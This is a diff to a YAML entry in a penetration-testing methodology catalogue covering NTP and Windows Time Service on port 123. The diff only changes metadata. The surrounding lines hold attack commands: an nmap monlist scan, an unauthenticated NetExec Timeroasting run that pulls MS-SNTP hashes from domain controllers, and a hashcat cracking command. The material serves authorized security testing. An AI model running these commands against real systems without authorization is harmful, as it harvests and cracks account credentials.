@@ -1,5 +1,6 @@
 id: ntp
 title: Network Time Protocol & Timeroasting (Port 123)
+kind: service
 category: network
 description: Comprehensive enumeration and exploitation methodology for NTP and Windows Time Service (W32Time) on UDP port 123. Covers NTP monlist query, server info inspection, unauthenticated Timeroasting against Active Directory Domain Controllers, and offline MS-SNTP hash cracking.
 triggers:
@@ -15,7 +16,7 @@ tags:
 techniques:
   - id: ntp-enum-info
     title: NTP Service Info & Monlist Query
-    phase: reconnaissance
+    phase: recon
     purpose: Inspect NTP server configuration, version information, peer associations, and test for NTP monlist reflection vulnerability.
     commands:
       - cmd: nmap -sU -p 123 --script ntp-info,ntp-monlist {{TARGET}}
@@ -29,7 +30,7 @@ techniques:
       - https://book.hacktricks.xyz/network-services-pentesting/pentesting-ntp
   - id: ntp-timeroast-nxc
     title: Timeroasting via NetExec (Extract MS-SNTP Digest Hashes)
-    phase: exploitation
+    phase: foothold
     purpose: Exploit Windows Time Service (W32Time) on the Domain Controller to request authenticated SNTP timestamps using account RIDs, extracting crackable MD5 authentication digests with zero initial credentials.
     commands:
       - cmd: nxc smb {{TARGET}} -u '' -p '' -M timeroast
@@ -45,7 +46,7 @@ techniques:
       - https://wadcoms.github.io/
   - id: ntp-crack-timeroast
     title: Crack Timeroast Hashes (Hashcat Mode 31300)
-    phase: exploitation
+    phase: foothold
     purpose: Crack the extracted MS-SNTP authentication digest hashes offline using Hashcat mode 31300 or John the Ripper.
     commands:
       - cmd: hashcat -m 31300 timeroast.hashes /usr/share/wordlists/rockyou.txt -r /usr/share/hashcat/rules/best64.rule -O
